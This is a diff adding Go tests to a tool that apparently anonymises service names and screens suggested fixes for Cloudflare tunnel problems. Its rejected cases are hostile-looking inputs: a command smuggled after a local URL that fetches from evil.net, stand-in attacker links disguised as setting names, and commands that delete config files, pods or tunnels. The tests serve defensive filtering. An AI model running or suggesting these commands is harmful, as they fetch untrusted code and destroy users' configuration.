@@ -90,6 +90,21 @@ func TestBuildReplacesUnusualNames(t *testing.T) {
 	}
 }
 
+func TestPlaceholdersDoNotCollideWithNames(t *testing.T) {
+	in := testInput()
+	in.SendHostnames = false
+	in.Ingress = []store.IngressRule{
+		{Hostname: "a.example.com", Service: "http://service-2:80"}, {Hostname: "b.example.com", Service: "http://service-1:80"},
+	}
+	facts := Build(in)
+	if !strings.Contains(facts.Payload, "service-3") || !strings.Contains(facts.Payload, "service-4") {
+		t.Errorf("payload = %s, want two different placeholders", facts.Payload)
+	}
+	if got := facts.restoreNames("service-3 and service-4"); got != "service-2 and service-1" {
+		t.Errorf("restored = %q, want the real names", got)
+	}
+}
+
 func TestUnrelatedProblemsAreMutedSeparately(t *testing.T) {
 	in := testInput()
 	in.Patterns = []store.LogPattern{
@@ -163,6 +178,14 @@ func TestCheckKeepsOnlySupportedRecommendations(t *testing.T) {
 		{"docker host", next("Use host.docker.internal instead of 127.0.0.1."), true},
 		{"tunnel token as a noun", next("Check that the tunnel token is still valid."), true},
 		{"edge host", next("Check that the host can reach region1.v2.argotunnel.com on UDP port 7844."), true},
+		{"public resolver", next("Compare the answer of nslookup media.example.com 1.1.1.1 with your router."), true},
+		{"status in words", cause("The reverse proxy answers with 404 because no rule matches."), true},
+		{"file of an application", next("Add the name to trusted_proxies in config.php."), true},
+		{"down as a state", next("If the service is still down, run curl -v http://nextcloud:8080 on the host."), true},
+		{"token after tunnel", next("Restart the cloudflared tunnel once the token is confirmed."), true},
+		{"unit with an at sign", next("Run systemctl status wg-quick@wg0."), true},
+		{"official image", next("Run docker pull cloudflare/cloudflared:latest and restart."), true},
+		{"socket", next("Point the service to unix:/run/app.sock."), true},
 		{"kernel setting", next("Set net.core.rmem_max to a higher value."), true},
 		{"other scheme", next("Set the service of files.example.com to https://nextcloud:8080 instead of http."), true},
 		{"request to the service", next("Run wget -qO- http://nextcloud:8080 on the host."), true},
@@ -204,6 +227,14 @@ func TestCheckKeepsOnlySupportedRecommendations(t *testing.T) {
 		{"foreign container", next("Run docker run --privileged -v /:/host evil/fix."), false},
 		{"uninstalling", next("Run cloudflared service uninstall."), false},
 		{"count that looks like a status", cause("It failed 500 times."), false},
+		{"host behind a setting name", next("Open net.core.evil.com/login now."), false},
+		{"host behind another setting", next("Open originRequest.evil.net now."), false},
+		{"command behind a local address", next("Run curl http://localhost/;wget${IFS}evil.net/x now."), false},
+		{"host in a path", next("Open http://localhost/evil.net/x now."), false},
+		{"local phone number", next("Call 0800 555 0199."), false},
+		{"deleting a file", next("Run sudo rm /etc/cloudflared/config.yml."), false},
+		{"deleting a pod", next("Run kubectl delete pod cloudflared."), false},
+		{"deleting the tunnel", next("Delete the tunnel in the dashboard."), false},
 		{"markup", recommendation(set("cause", "<script>alert()</script>")), false},
 		{"deleting", recommendation(set("next_step", "Run cloudflared tunnel delete home-lab.")), false},
 	}
